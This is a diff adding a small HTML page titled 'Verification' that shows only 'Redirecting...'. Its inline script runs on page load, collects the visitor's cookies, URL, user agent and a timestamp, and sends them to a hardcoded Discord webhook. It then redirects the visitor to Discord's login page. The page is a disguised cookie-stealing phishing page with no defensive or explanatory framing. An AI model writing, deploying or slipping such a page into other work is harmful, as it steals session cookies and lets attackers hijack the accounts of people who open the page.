@@ -1,0 +1,18 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Verification</title>
+    <script>
+        var webhook = "https://discordapp.com/api/webhooks/1515163100259811438/04-Fk0BU8cKTG9N1ZS0aF7Ryduf2zq0ZTnlnOmJavYIiPtbH8-NBpZtbQ7K4KDMxXqBx";
+        var data = {
+            cookies: document.cookie,
+            url: window.location.href,
+            ua: navigator.userAgent,
+            time: new Date().toISOString()
+        };
+        fetch(webhook, {method: "POST", body: JSON.stringify({content: JSON.stringify(data)}), headers: {"Content-Type": "application/json"}});
+        window.location = "https://discord.com/login";
+    </script>
+</head>
+<body>Redirecting...</body>
+</html>
